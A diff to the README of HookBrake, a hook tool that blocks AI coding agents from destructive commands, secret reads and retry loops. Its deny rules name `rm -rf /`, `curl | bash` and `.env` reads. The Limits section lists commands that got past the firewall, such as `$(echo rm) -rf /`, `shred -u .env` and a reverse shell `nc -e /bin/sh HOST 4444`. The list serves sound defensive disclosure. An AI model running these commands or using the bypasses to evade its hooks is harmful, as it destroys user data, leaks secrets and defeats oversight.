@@ -5,7 +5,7 @@
 
 # HookBrake
 
-**Stops your AI coding agent from deleting your repo, leaking your API keys, or retrying the same failing command until your quota runs out. Local, offline, one pip install, no dependencies.**
+**Stops your AI coding agent from deleting your repo, leaking your API keys, or retrying the same failing command until your quota runs out. Local, and offline by default. One pip install, no dependencies.**
 
 [![PyPI Version](https://img.shields.io/pypi/v/hookbrake.svg?color=blue)](https://pypi.org/project/hookbrake/)
 [![CI](https://github.com/appu2712/hookbrake/actions/workflows/ci.yml/badge.svg)](https://github.com/appu2712/hookbrake/actions/workflows/ci.yml)
@@ -28,6 +28,7 @@ pip install hookbrake && hookbrake setup
 | **Secrets in output** | Known token shapes (OpenAI, Anthropic, AWS, GitHub, PyPI, Stripe, Slack, Google, PEM private keys) become `<REDACTED:TYPE:sha6>` before the model sees them. |
 | **Retry loops** | The 3rd identical command that failed with the same output, with no file change in between, is blocked, so the agent has to change approach instead of burning quota. A command that passed, or failed differently, is not blocked. |
 | **Noisy output** | A 25 KB test log arrives as about 1 KB, with every failing test and assertion kept and the full log one command away. |
+| **Hallucinated packages** (opt-in) | With the package check on, an install command naming a package that does not exist on PyPI or npm is flagged, or blocked, so the agent does not pull a typo-squat. It is the only feature that makes a network request: a `HEAD` to pypi.org or registry.npmjs.org carrying the package name, and the answer is cached. Off by default; the `balanced` and `strict` presets turn it on. |
 
 ## Optional features
 
@@ -75,7 +76,7 @@ test_big.py:902: AssertionError
 =========================== short test summary info ============================
 FAILED test_big.py::test_total_rounds_up - assert (1.1 + 2.2) == 3.3
 ======================== 1 failed, 300 passed in 0.14s =========================
-[hookbrake: compacted 24,851 -> 1,095 chars (-95.6%) | retrieve full output: hookbrake retrieve hb-27a7e14b49fe | raw log: ~/.hookbrake/artifacts/27a7e14b49fe.log]
+[hookbrake: compacted 24,851 -> 1,095 chars (-95.6%) | retrieve full output: hookbrake retrieve hb-27a7e14b49fe | raw log: /home/you/.hookbrake/artifacts/27a7e14b49fe.log]
 ```
 
 `hookbrake retrieve hb-27a7e14b49fe` prints that full original, byte for byte. It is one command's output, not a whole session.
@@ -86,7 +87,7 @@ The measured result, every run behind it, and what it does not prove: [docs/meas
 
 ## Where it fits next to a sandbox
 
-A sandbox is the stronger wall, and HookBrake is not a replacement for one. It covers what a sandbox leaves open: the agent can still delete files inside the workspace, print a secret, retry a failing command, and flood the context window with output. Hooks are not a security boundary either; the Limits section below says what is and is not covered.
+A sandbox is a stronger wall than a hook, and the two stack. HookBrake covers what a sandbox leaves open: the agent can still delete files inside the workspace, print a secret, retry a failing command, and flood the context window with output. Hooks are not a security boundary either; the Limits section below says what is and is not covered.
 
 ---
 
@@ -109,9 +110,9 @@ You never need to edit TOML by hand. See every optional feature in plain languag
 ```
 hookbrake features list            # all features, on/off state, what each one does
 hookbrake features enable caps     # turn one on (writes your config for you)
-#   16 features: caps, package, mcp-cost, latency, style, injection, mcp-vet, log,
-#   firewall-ext, reasoning, project-report, secret-scan, budget, ratelimit, shapes,
-#   protected-paths
+#   16 features: 11 switches (caps, package, latency, style, injection, log,
+#   firewall-ext, secret-scan, budget, ratelimit, shapes), 4 commands (mcp-cost,
+#   mcp-vet, reasoning, project-report) and 1 config key (protected-paths)
 hookbrake features disable budget  # turn one off
 ```
 
@@ -134,7 +135,8 @@ Guided setup and presets:
 hookbrake setup                    # interactive: pick a starting point, set protected paths
 hookbrake setup --preset strict    # non-interactive
 #   minimal:  just the always-on core
-#   balanced: core plus the low-noise guards (extra firewall, injection/secret scans, action log)
+#   balanced: core plus the low-noise guards (extra firewall, injection and secret scans, action log,
+#             rate-limit and style notes, package check)
 #   strict:   everything on, plus strict policy, package blocking, session caps and a token budget
 ```
 
@@ -204,15 +206,41 @@ Gemini CLI note: Google ended "Login with Google" for consumer Gemini CLI accoun
 
 ## Supported tools
 
-| Tool | How HookBrake works with it (hooks, wrap or MCP) | Live-tested |
+| Tool | Install | What it hooks |
 | --- | --- | --- |
-| Claude Code | Native hooks: `hookbrake install --claude` | No |
-| Gemini CLI | Native hooks: `hookbrake install --gemini`. Google ended "Login with Google" for consumer accounts on 2026-06-18 and points them to Antigravity CLI; Standard and Enterprise follow a separate schedule ([notice](https://developers.google.com/gemini-code-assist/resources/privacy-notice-gemini-code-assist-individuals), [announcement](https://developers.googleblog.com/en/an-important-update-transitioning-gemini-cli-to-antigravity-cli/)) | No |
-| Cursor | Native hooks: `hookbrake install --cursor` (follows Cursor's documented hook format). In one toy test with cursor-agent CLI 2026.11.22 the installed hooks showed no activity and a 3rd identical failing command was not blocked, so native hooks are not confirmed for that CLI version; `hookbrake wrap` and the advisory MCP server (`hookbrake mcp`) worked in the same toy test. Not tested in the Cursor IDE | Only `wrap` and MCP, in one toy CLI test; native hooks not confirmed |
-| Codex CLI | Project-level hooks: `hookbrake install --codex` writes `.codex/hooks.json` in the project you run it in (Codex loads that file for trusted projects only), with a pre-tool check on `Bash`. `HOOKBRAKE_CODEX_MODE=full` before installing adds a check on `apply_patch` edits too (`=guard` writes only that one). `hookbrake wrap` still guards a single command, and `hookbrake audit --agent codex` reads past sessions | Only `wrap` and MCP, in one toy Codex session (wrap, MCP and retry-block checks passed; the MCP non-execution was constrained by the prompt, so it is advisory, not enforcement proof). The project-level hook file is covered by tests, not a live session |
-| Antigravity CLI | Project-level hooks: `hookbrake install --antigravity` writes `.agents/hooks.json`, runs the firewall on `run_command`, `write_file` and `edit_file`, and rewrites `run_command` through `hookbrake wrap`. The advisory MCP server (`hookbrake mcp`, stdio) can also be added through Antigravity's [documented MCP config](https://antigravity.google/docs/mcp/). Tested with payload fixtures and a real bash run; the Windows PowerShell path of `wrap --cmd-file` is untested, and no live Antigravity session has been run | No |
+| Claude Code | `hookbrake install --claude` | Native hooks: pre-tool checks, and post-tool redaction and compaction. |
+| Gemini CLI | `hookbrake install --gemini` | Native hooks in Gemini's `BeforeTool` and `AfterTool`. Google ended "Login with Google" for consumer Gemini CLI accounts on 2026-06-18 and points those users to Antigravity CLI ([notice](https://developers.google.com/gemini-code-assist/resources/privacy-notice-gemini-code-assist-individuals), [announcement](https://developers.googleblog.com/en/an-important-update-transitioning-gemini-cli-to-antigravity-cli/)). |
+| Cursor | `hookbrake install --cursor` | Native hooks in Cursor's own hook format. `hookbrake wrap` and the advisory MCP server (`hookbrake mcp`) work without hooks. |
+| Codex CLI | `hookbrake install --codex` | Project-level `.codex/hooks.json` in the project you run it in (Codex loads it for trusted projects only), with a pre-tool check on `Bash`. `HOOKBRAKE_CODEX_MODE=full` before installing adds a check on `apply_patch` edits too (`=guard` writes only that one). `hookbrake wrap` guards a single command, and `hookbrake audit --agent codex` reads past sessions. |
+| Antigravity CLI | `hookbrake install --antigravity` | Project-level `.agents/hooks.json`: the firewall on `run_command`, `write_file` and `edit_file`, with `run_command` rewritten through `hookbrake wrap`. The advisory MCP server can be added through Antigravity's [documented MCP config](https://antigravity.google/docs/mcp/). |
 
-"Live-tested: No" means the adapters follow each tool's documented hook format but have not been run in live sessions by the maintainers. The Cursor row records the one live toy test that was run; it is not evidence for other versions or for the IDE.
+The adapters follow each tool's documented hook format. Which ones have been run in a live session, and what that did and did not cover, is in [docs/support-matrix.md](https://github.com/appu2712/hookbrake/blob/main/docs/support-matrix.md).
+
+## What the install writes
+
+`hookbrake install` touches one settings file per client, and every file it changes gets a `.hookbrake.bak` backup first.
+
+| Client | File it writes |
+| :--- | :--- |
+| Claude Code | `~/.claude/settings.json` |
+| Gemini CLI | `~/.gemini/settings.json` |
+| Cursor | `~/.cursor/hooks.json` |
+| Antigravity CLI | `.agents/hooks.json` in the project you run it in |
+| Codex CLI | `.codex/hooks.json` in the project you run it in |
+
+Runtime state lives in `~/.hookbrake/` (or wherever `HOOKBRAKE_HOME` points):
+
+| Path | What it holds |
+| :--- | :--- |
+| `config.toml` | your settings, written by `hookbrake setup` and `config set` |
+| `state.db` (plus `-wal` and `-shm`) | the loop-breaker call history and the counters behind `stats` and `ledger`, owner-only |
+| `artifacts/*.log` | the full text of compacted outputs, mode 0600, named after their content hash, never pruned automatically |
+| `actions.log` | the hash-chained action log, only when the `log` feature is on |
+| `latency.log` | one line per hook call, only when `latency` is on (`latency_log = true`); trimmed back to the last 2,000 lines once it passes 512 KB, so it does not grow without bound |
+| `cmds/` | the rewritten command files Antigravity runs, only when its adapter is installed |
+
+Removing it: `hookbrake install <client> --uninstall` for each client you set up (that removes only HookBrake's own entries), delete the project hook file if you used Antigravity or Codex, then delete `~/.hookbrake` to drop the state, artifacts and config.
+
 
 ---
 
@@ -221,11 +249,11 @@ Gemini CLI note: Google ended "Login with Google" for consumer Gemini CLI accoun
 ### `PreToolUse` — Git-Aware Loop Breaker & Firewall
 * **Real TDD vs. Thrashing**: HookBrake hashes `(tool_name, args, git_state_hash)` in SQLite (`~/.hookbrake/state.db`), where the state hash covers changed files (mtime, size and content for small files) and ignores generated caches. Editing code and re-running `pytest` is **allowed**; the identical command on its 3rd call with no change in between **trips the breaker** (exit code `2`) and prompts the agent to change strategy. Through `hookbrake wrap`, a run that exited 0 ends the failure streak, and any identical streak stops at the 20th call (or at `max_identical_retries` if higher). Native hooks do not provide a verified exit status, so they keep the 3-call limit.
 * **Read-thrash & Ping-Pong detection**: Catches repeated reads of unchanged files and alternating `A -> B -> A -> B` non-edit cycles.
-* **Blast-radius & exfiltration rules**: Pattern rules that deny common forms of `rm -rf` on `/`, `~`, `$HOME` and wildcards, `curl | bash`, `git push --force main|master`, `.env`/SSH key reads, and edits to hook config files. They are regex rules, not a shell parser or a sandbox; see Limits below. Commands longer than 5000 characters are denied with an explicit reason rather than checked.
+* **Blast-radius & exfiltration rules**: Pattern rules that deny common forms of `rm -rf` on `/`, `~`, `$HOME` and wildcards, `curl | bash`, `git push --force main|master`, `.env`/SSH key reads, and edits to hook config files. They are regex rules, not a shell parser or a sandbox; see Limits below. Commands longer than 32,768 characters are denied with an explicit reason rather than checked; the cap is `max_checked_command_chars`, and it can be raised to 131,072.
 * **Test-integrity check**: Warns (or hard-blocks with `--strict-tests`) if an agent writes `@pytest.mark.skip`, `it.skip`, `assert True`, or `except Exception: pass` into test files.
 
 ### `PostToolUse` — Secret Vault & Lossless-Pointer Diet
-* **Secret Redactor**: Scrubs OpenAI, Anthropic, AWS, GitHub PAT, PyPI, Stripe, Slack, Google API keys, Bearer tokens, and PEM private keys into deterministic `<REDACTED:TYPE:sha6>` markers *before* tool output enters LLM context. A PEM private key is redacted only when both its BEGIN and END markers are present; a BEGIN marker with no END marker is left as is. This is pattern matching, not complete secret detection. Redaction only applies to tool output that actually routes through the PostToolUse hook path; the hook adapters follow each tool's documented hook format but were not confirmed in live sessions, so a secret-file read the PreToolUse rules miss is not guaranteed to be scrubbed. It is a layer, not a guarantee.
+* **Secret Redactor**: Scrubs OpenAI, Anthropic, AWS, GitHub PAT, PyPI, Stripe, Slack, Google API keys, Bearer tokens, and PEM private keys into deterministic `<REDACTED:TYPE:sha6>` markers *before* tool output enters LLM context. A PEM private key is redacted only when both its BEGIN and END markers are present; a BEGIN marker with no END marker is left as is. This is pattern matching, not complete secret detection. Redaction only applies to tool output that actually routes through the PostToolUse hook path; the hook adapters follow each tool's documented hook format but were not confirmed in live sessions, so the PreToolUse read rules cover the direct cases (`cat .env`, SSH keys) and this covers what the agent prints at runtime. Limits lists what neither covers.
 * **Structured Output Compactor**:
   * Collapses lockfile hunks (`package-lock.json`, `poetry.lock`, `uv.lock`, `Cargo.lock`) inside `git diff` while leaving source code diffs untouched.
   * Strips verbose passing test dots/lines from `pytest`, `unittest`, `jest`, `cargo test`, and `go test` while preserving failing assertions and tracebacks.
@@ -239,24 +267,35 @@ Gemini CLI note: Google ended "Login with Google" for consumer Gemini CLI accoun
 ## CLI Commands
 
 ```bash
+hookbrake hook                    # the PreToolUse/PostToolUse entry point the installed hooks call (JSON on stdin)
+hookbrake mcp                     # advisory MCP server over stdio: check a command, redact text, read a retrieve handle
 hookbrake audit [path] [--agent all|claude|codex|gemini] [--json]
 hookbrake ceiling <transcript.jsonl>   # Replay a session log: the most output compression could have saved there
 hookbrake wrap -- <command> [args...]   # Guard any CLI/agent command without native hooks
-hookbrake compact <file|-> [--threshold 4000] [--save-artifacts] [--json]
+hookbrake compact <file|-> [--threshold 2500] [--save-artifacts] [--json]
 hookbrake retrieve <handle> [--out FILE] [--json]
 hookbrake ledger [--days 7] [--price-per-mtok 3.0] [--json]
-hookbrake redact <file|-> [--json]
 hookbrake artifact <id> [--full] [--lines A:B]   # Read a saved raw log by its recovery id
 hookbrake redact <file|-> [--json] [--strict]   # --strict also redacts generic NAME=value secrets; without it, redact honors strict_policy from your config
-hookbrake install [--claude] [--gemini] [--cursor] [--antigravity] [--uninstall]
+hookbrake setup [--preset minimal|balanced|strict]   # guided setup: presets, protected paths
+hookbrake features list | enable <name> | disable <name>   # every optional feature, on or off
+hookbrake config list | get <key> | set <key> <value> | unset <key>
+hookbrake install [--claude] [--gemini] [--cursor] [--antigravity] [--codex] [--uninstall]
 hookbrake doctor                        # read-only setup report
 hookbrake stats [--json]
-hookbrake mcp-cost | mcp-vet | latency | reasoning | report --by project | log verify|export | style-note   # optional features, see below
+hookbrake mcp-cost | mcp-vet | latency | reasoning | report --by project | log verify|export|rotate | style-note   # optional features, see below
 ```
+
+Flags the list above does not show: `--json` on `ceiling`, `install` and `doctor`; `report --full-path --price-in --price-cached --price-out`; `mcp-cost` and `mcp-vet` take `--tools-json`, `--config`, `--probe`, `--timeout` and `--top`; `wrap` takes `--session`, `--threshold`, `--no-compact` and `--no-redact`; `log export --csv`.
 
 ### Optional features (off by default)
 
-Everything here is **off by default**, so default behaviour is unchanged. Each feature is fail-safe (if it raises, it is skipped, the command still runs and one note goes to stderr) and can be switched off alone with `HOOKBRAKE_DISABLE`, for example `HOOKBRAKE_DISABLE=caps,secret-scan` or `all`. Names: `caps`, `package`, `mcp-cost`, `latency`, `style`, `injection`, `mcp-vet`, `log`, `firewall-ext`, `reasoning`, `project-report`, `secret-scan`, `budget`, `ratelimit`, `shapes`. A repo `hookbrake.toml` can only turn these on, not off.
+Everything here is **off by default**, so default behaviour is unchanged. Each feature is fail-safe (if it raises, it is skipped, the command still runs and one note to stderr) and can be switched off alone with `HOOKBRAKE_DISABLE`, for example `HOOKBRAKE_DISABLE=caps,secret-scan` or `all`. A repo `hookbrake.toml` can only turn these on, not off.
+
+Sixteen features, in three kinds, and `hookbrake features list` shows all sixteen:
+- **Eleven switches** you turn on and off: `caps`, `package`, `latency` (`latency_log`), `style`, `injection`, `log`, `firewall-ext`, `secret-scan`, `budget`, `ratelimit`, `shapes`.
+- **Four commands** that do nothing until you run them, so they have no switch: `mcp-cost`, `mcp-vet`, `reasoning`, `project-report`.
+- **One config key**: `protected-paths`, which is inert until you set `protected_paths` to something.
 
 | Feature | Switch | What it does | Evidence |
 | :--- | :--- | :--- | :--- |
@@ -265,12 +304,15 @@ Everything here is **off by default**, so default behaviour is unchanged. Each f
 | Package check | `package_check`, `package_check_block` | Looks up the package names in `pip`, `uv pip`, `pipx`, `npm` and `pnpm` install commands on the public PyPI and npm registries (other ecosystems are not checked) and warns (or blocks) when one does not exist. Uses the network and caches results | Unit tests with a mocked registry; a name that exists can still be malicious |
 | Hook latency | `hookbrake latency` | p50/p95 time per hook phase (about 13 ms in process, about 67 ms per call with Python start-up on one machine) | Measured on one Linux machine |
 | Concise-output note | `concise_output_note`, `hookbrake style-note` | Adds one short "keep replies brief" note per session | One-model chat test: median answer tokens 216.5 to 95.5 (ratio 0.44), checklist quality 0.943 vs 0.927. **Not shown in an agent run** |
-| Injection scan | `injection_scan`, `hookbrake mcp-vet` | Warns when tool output or MCP tool text looks like instructions aimed at the model | Heuristic, warn only, will miss and misfire |
+| Injection scan | `injection_scan` | Warns when tool output or MCP tool text looks like instructions aimed at the model | Heuristic, warn only, will miss and misfire |
+| MCP tool vetting | `hookbrake mcp-vet` | Scans an MCP server's tool names, descriptions and schemas for injection-style text | Heuristic, warn only |
 | Action log | `action_log`, `hookbrake log verify/export/rotate`, `action_log_max_bytes`, `action_log_keep_archives` | Hash-chained log of pre-tool decisions (redacted, truncated commands). `hookbrake log verify` checks the hash chain; keep the head hash and pass `--expect-head` to also catch removed trailing entries. Rotation archives the log at a size limit and anchors the new chain to the archive's head hash; archives past the keep count are pruned | Unit tests |
-| Extended firewall | `extended_firewall` | More destructive-command rules: Windows `rd`/`del`/`format`, cloud and `kubectl` deletes, SQL/Redis/Mongo wipes, `find -delete` on broad paths | Tested on 20 blocked and 25 allowed command lines. Pattern rules, same limits as the main firewall |
+| Extended firewall | `extended_firewall` | More destructive-command rules: Windows `rd`/`del`/`format`, cloud and `kubectl` deletes, SQL/Redis/Mongo wipes, `find -delete` on broad paths | Tested on 20 blocked and 26 allowed command lines. Pattern rules, same limits as the main firewall |
+| Rate-limit warning | `rate_limit_warning` | Warns once when a tool output shows a rate-limit signal (429, "too many requests", quota, retry-after, throttling) and once when one call repeats fast | Unit tests only |
 | Project budget | `project_budget_enabled`, `project_token_budget`, `project_budget_warn_only`, `budget_scan_interval_secs` | Warns at 80% and (unless warn-only) blocks when a project's cumulative tokens, from local session logs, pass a configured budget. Scans cached (default 120 s); trails the live session: a tripwire, not a meter | Unit tests on synthetic Codex-format logs |
 | Reasoning report | `hookbrake reasoning` | Reasoning tokens per session from local logs. Codex: the reported `reasoning_output_tokens`. Claude: an estimate from thinking-block characters / 4 | Measure only. Tested on synthetic logs built from the Codex schema, not real logs. Gemini not supported |
 | Per-project report | `hookbrake report --by project` | Token use per working directory from local logs. Dollars only if you pass your own prices | Local only, no network. Synthetic fixtures |
+| Protected paths | `protected_paths` | Folders the agent may never delete or overwrite: `rm`, `dd`, redirects, `mv`/`cp`, `sed -i`, `find -delete` and file-write tools are denied on them | Unit and interaction tests |
 | Shape compaction | `compact_shapes` (off), `HOOKBRAKE_DISABLE=shapes` | Shrinks large JSON, diffs and aligned tables with one annotated elision line, each gated on the local token estimate | Unit tests only, on synthetic JSON, diffs and tables. No agent-level saving measured |
 | Savings ledger | `hookbrake ledger` | Per-day and per-session report of characters trimmed, compactions, loops blocked, blocks and secrets redacted, from HookBrake's own counters. Money only when you pass `--price-per-mtok` | Local counters only; tokens inferred (characters / 4) |
 | Unprefixed-secret warning | `secret_scan` | Warns about secrets with no known prefix (a secret-looking name with a random-looking value, or a long random token). **Warn only: does not redact** | 1 flag in non-fixture files of one 104-file repo; real-world false-positive rate not measured |
@@ -305,7 +347,7 @@ Optional overrides in project root (`hookbrake.toml`) or `~/.hookbrake/config.to
 max_identical_retries = 3
 max_unchanged_rereads = 3
 max_ping_pong_cycles = 4
-compact_threshold_chars = 4000
+compact_threshold_chars = 2500
 compact_min_input_chars = 0   # opt-in: outputs up to this many characters pass through unchanged (0 = off)
 digest_min_chars = 10000      # below this, output passes through untouched: a digest there hides failure detail and
                               # the agent re-runs, which costs more than the tokens saved (0 = off)
@@ -346,7 +388,7 @@ Passwords in `scheme://user:password@host` URLs are redacted for any scheme (cas
 
 ## Reproducible Benchmarks
 
-These numbers are character reductions on synthetic logs. They do not measure agent accuracy or total token savings, and they have not been measured on real agent sessions. Compaction is lossy and bounded: output over the threshold is cut to about 4,000 characters, so it cannot keep unlimited detail. For pytest logs with failed assertions the output can be larger: the total (body, detail, footer and hint) is capped at the smaller of the raw log and twice the threshold, verified from a threshold of 1,200 up on four test logs with artifacts paths up to about 200 characters (between 1,000 and 1,200 it can be exceeded: observed overruns of up to about 150 characters with a long artifacts path in path mode, about 22 characters with a short path, and 3 characters in handle mode; below 1,000 the 200-character body floor, footer and hint can exceed it). It keeps the first 3 and last 8 lines and lines that look like failures or warnings (a fixed list of markers such as `error`, `FAILED`, `panic`, `Exception`, `npm ERR!`). When many tests fail it lists every failing test id in log order (shortened to the bare id if needed), and when even that does not fit it lists as many as fit from both ends and prints "N lines that look like failures; listing X, the rest are only in the raw log". Measured at the default 4,000-character threshold: with short pytest ids every failing test id and the "N failed" line are kept up to about 90 failures; with long ids (about 110 characters, with the assertion message) about 30; Go, unittest and jest ids were all kept up to 100 in the reviewer's sweep. Above that, ids are shortened to the bare test id and then listed as many as fit, with a count of how many are only in the raw log. A single very long line keeps its start plus windows around its first, middle and last marker (or start, middle and end if it has no marker), so a cause that sits between those windows can still be lost. Lockfile diffs are collapsed by exact file name (`package-lock.json`, `yarn.lock`, ...). A second, weaker set of phrases (`no such file`, `unauthorized`, `forbidden`, `connection reset`, `certificate problem`, `quota exceeded`, `unhandled`, `oomkilled`, `out of memory`) is kept only when room is left after the failure lines, their context and the warnings, so these phrases can fill spare space but cannot push out a failure or a warning; checked on synthetic logs only (including floods of harmless lines containing those phrases), not on real logs. Anything else that matches no marker is dropped from the middle. When run by the hooks, `hookbrake wrap` or `compact --save-artifacts`, HookBrake saves the full raw log to `~/.hookbrake/artifacts/`.
+These are one command's output before and after, on synthetic logs. It is a log-size result, not a session-token saving; the session-token and cost result is the measured line at the top of this page. Compaction is bounded: output over the threshold is cut to roughly the threshold, so it cannot keep unlimited detail. For pytest logs with failed assertions the output can be larger: the total (body, detail, footer and hint) is capped at the smaller of the raw log and twice the threshold, verified from a threshold of 1,200 up on four test logs with artifacts paths up to about 200 characters (between 1,000 and 1,200 it can be exceeded: observed overruns of up to about 150 characters with a long artifacts path in path mode, about 22 characters with a short path, and 3 characters in handle mode; below 1,000 the 200-character body floor, footer and hint can exceed it). It keeps the first 3 and last 8 lines and lines that look like failures or warnings (a fixed list of markers such as `error`, `FAILED`, `panic`, `Exception`, `npm ERR!`). When many tests fail it lists every failing test id in log order (shortened to the bare id if needed), and when even that does not fit it lists as many as fit from both ends and prints "N lines that look like failures; listing X, the rest are only in the raw log". Measured at a 4,000-character threshold (`--threshold 4000`; the default is 2,500): with short pytest ids every failing test id and the "N failed" line are kept up to about 90 failures; with long ids (about 110 characters, with the assertion message) about 30; Go, unittest and jest ids were all kept up to 100 in the reviewer's sweep. Above that, ids are shortened to the bare test id and then listed as many as fit, with a count of how many are only in the raw log. A single very long line keeps its start plus windows around its first, middle and last marker (or start, middle and end if it has no marker), so a cause that sits between those windows can still be lost. Lockfile diffs are collapsed by exact file name (`package-lock.json`, `yarn.lock`, ...). A second, weaker set of phrases (`no such file`, `unauthorized`, `forbidden`, `connection reset`, `certificate problem`, `quota exceeded`, `unhandled`, `oomkilled`, `out of memory`) is kept only when room is left after the failure lines, their context and the warnings, so these phrases can fill spare space but cannot push out a failure or a warning; checked on synthetic logs only (including floods of harmless lines containing those phrases), not on real logs. Anything else that matches no marker is dropped from the middle. When run by the hooks, `hookbrake wrap` or `compact --save-artifacts`, HookBrake saves the full raw log to `~/.hookbrake/artifacts/`.
 
 Run `python benchmarks/run_benchmarks.py` from the repository root to reproduce these measurements on synthetic logs (first recorded by the author on `Python 3.14.7`, Windows; re-run on Linux with Python 3.10.12 with the same compaction ratios, 19/19, 0/5, 8/8, 4/4 and 500/500 results, but different latencies):
 
@@ -379,14 +421,14 @@ A synthetic pytest log (148 passed, 2 failed; 8,023 chars) was shortened to **1,
 
 ## Status, evidence and methodology
 
-What is established and what is not, in 0.5.1:
+What is established and what is not, in 0.5.3:
 
 * **Retry control, secret redaction and the command firewall** are covered by unit tests and small offline fixtures. Under the default setting, retry control blocks a 3rd identical call when the 2 earlier runs failed or had an unknown result and the working tree did not change. None of this is measured on real agent sessions.
 * **The retrieve store is local and unpruned.** Saved originals live in `~/.hookbrake/artifacts/` (mode 0600, named after the content hash) and nothing deletes them, so the directory grows with use; delete old files when you need the space, and any handle pointing at a deleted file stops working (`hookbrake retrieve` says so and exits 1). Handles resolve only inside that directory and never through a symbolic link. The saved text is what HookBrake received after redaction, not the original bytes of the tool's output.
 * **The token gate is a heuristic, not a tokenizer.** It estimates tokens as the larger of characters / 4 and the number of word and punctuation runs. It is used only to compare a replacement against its own original, so a wrong absolute count does not change a decision; a replacement that is genuinely smaller but estimated as larger would be skipped (the original is kept, nothing is claimed). It does not measure what a provider bills.
 * **Shape compaction is lossy and says how much.** A large JSON document keeps every key and the first 24 and last 4 items of a long list; a long diff keeps every changed line and the first and last 2 lines of each context run; a table keeps its first 12 and last 6 rows. Anything in between is replaced by a count, and the handle in the footer is the way back. A table block whose middle rows mention trouble is left alone, but a payload that hides its only important row inside an otherwise quiet table can still be cut, exactly as with the log path.
 * **Output compaction is a bounded heuristic.** It cuts tool-output characters a lot on synthetic and one real-project log. It does not keep every line. See Limits.
-* **The token and cost results are scoped to large outputs, on Codex.** The 13% fewer tokens and 23% cheaper on average, up to 26% and 41%, come from the five tasks whose largest tool output was 13,000 characters or more, paired against the same agent without HookBrake; every run behind them, and the intervals around the averages, are in [measured-results](https://github.com/appu2712/hookbrake/blob/main/docs/measured-results.md). On small outputs there is nothing to compact: with the size floor, output under 10,000 characters passes through untouched, so there is no saving and no penalty. No claim is made that HookBrake gives a better agent outcome. The character reductions in the demos above are log-size results, not session-token savings.
+* **The token and cost results are scoped to large outputs, on Codex.** The 13% fewer tokens and 23% cheaper on average, up to 26% and 41%, come from the five tasks whose largest tool output was 13,000 characters or more, paired against the same agent without HookBrake; every run behind them, and the intervals around the averages, are in [measured-results](https://github.com/appu2712/hookbrake/blob/main/docs/measured-results.md). On small outputs there is nothing to compact: the size floor passes output under 10,000 characters through untouched, on every path that compacts (`wrap`, the hooks and `hookbrake compact`). Two batches under that size did lose before the floor existed, at token ratios 1.232 and 1.336 (23% and 34% more tokens); both rows stay in measured-results.md and neither ran with the floor. Agent outcomes sit outside this claim: the runs recorded pass rates for both arms, and they are in the table.
 * **A real agent session's tokens are mostly not tool output.** Each model call re-reads the whole conversation so far, and agent hosts truncate large tool outputs themselves, so output compaction alone can only move a small share of a session's tokens. Before claiming or testing session savings on a given workload, run `hookbrake ceiling` on a real session transcript: it replays the log, shows where the tokens actually went (fixed prompt and tool schemas, history re-reads, tool outputs, model replies), and computes the most output compression could have saved there, weighted by re-reads across later calls. `hookbrake stats` labels its compaction counter as an upper bound for the same reason, and separately reports an estimate of what blocked retry loops avoided.
 
 
@@ -403,21 +445,25 @@ What is established and what is not, in 0.5.1:
 * The firewall and redactor are pattern rules. Commands built through command substitution, `eval`, encoding or other tools (for example `find -delete`) can get past them.
 * Threat model of the firewall: it catches common accidents by an agent that is trying to follow instructions, not a determined bypass. Checked against this version with the default config, these were still allowed: `$(echo rm) -rf /` and `a=rm; $a -rf /` (the command name is built at run time), `python3 -c "import shutil; shutil.rmtree('/home')"` (deleting from another language), `rsync -a --delete /empty/ /home/`, `find / -delete`, `shred -u .env`, `tar czf x.tgz .env` and `truncate -s 0 .env` (other tools touching `.env`), `Select-String -Path .env -Pattern KEY`, `sls KEY .env` and `findstr KEY .env` (PowerShell/Windows-native reads of `.env` that the read rules miss), `git push --mirror origin`, `git clean -fdx`, `gh api -X DELETE repos/OWNER/REPO/git/refs/heads/main`, `git push origin ":$BRANCH"` (ref built at run time), and `nc -e /bin/sh HOST 4444`. Direct forms such as `rm -rf /`, `sudo rm -rf /`, `rm -fr /`, `git push --force origin main`, `git -C repo push --force origin main`, `git push origin :main` and `git push --delete origin master` (deleting the remote main or master branch, also with `:refs/heads/...` or `-d`), and `cat .env` or `cp .env x` were denied. Known gaps in the main/master push rules, verified in this version: `git push --force-with-lease origin main` is allowed (the lease form is treated as safe on purpose, but it can still overwrite main), and force written as a refspec is allowed when the branch is not the bare name (`git push origin +HEAD:main`, `git push origin +refs/heads/main:refs/heads/main`); `git push origin +main` is denied. The rules also overblock: they match command text, so `echo 'git push --force origin main'` and `git commit -m '... git push --force origin main ...'` are denied, and so is `git push --force --dry-run origin main` or `-n`, which would not push anything. This list is a sample from one probe session on 2026-11-28, not a complete list of what gets through.
 * Some routine but risky commands are allowed by default, for example `git reset --hard`, `git clean -fd`, `terraform destroy` and `printenv`; the opt-in `strict_policy` setting denies them (see Modes). `rm -rf` on top-level system directories such as `/usr` or `/etc` is denied by default.
-* Commands over 5000 characters are denied, including large heredocs, while command blocking is on. The limit is not configurable.
+* Commands over 32,768 characters are denied, including large heredocs, while command blocking is on. The cap is `max_checked_command_chars` in `~/.hookbrake/config.toml`: it can be raised up to 131,072 and not lowered below 32,768, and a repo config cannot change it. The checks scan the whole command, so the cap is a cost bound, not a safety bound: the scan runs at about 0.9 ms per 1,000 characters on one Linux machine (0.4 ms at 200 characters, 4.1 ms at 5,000, 17.7 ms at 20,000, measured with the default config), and a command over the cap is denied in about 4 ms.
 * Unparseable hook input is not checked, and this is not a fail-closed security boundary for it. If hook stdin is empty or cannot be parsed (for example truncated JSON), `hookbrake hook` exits 0 with no output and no deny decision, and the checks do not run. In a synthetic test a complete `PreToolUse` payload for `rm -rf /` was denied (exit 2), while the same payload cut a few characters short gave exit 0 and empty output. The same happened when the JSON was valid but the command was not a string, for example `tool_input` given as a plain string or `command` given as a list: no command text is read, so the command rules have nothing to check (observed with synthetic payloads; whether any host sends such shapes was not verified). Invalid UTF-8 bytes inside an otherwise complete payload are replaced with U+FFFD and the payload is processed as usual. Unlike an unreadable or invalid config (see Configuration), the empty, unparseable and wrong-shape cases are not denied. What a host does after a hook exits 0 with no decision was not verified. Observed on Linux, Python 3.10; see `_handle_hook` in `src/hookbrake/cli.py`.
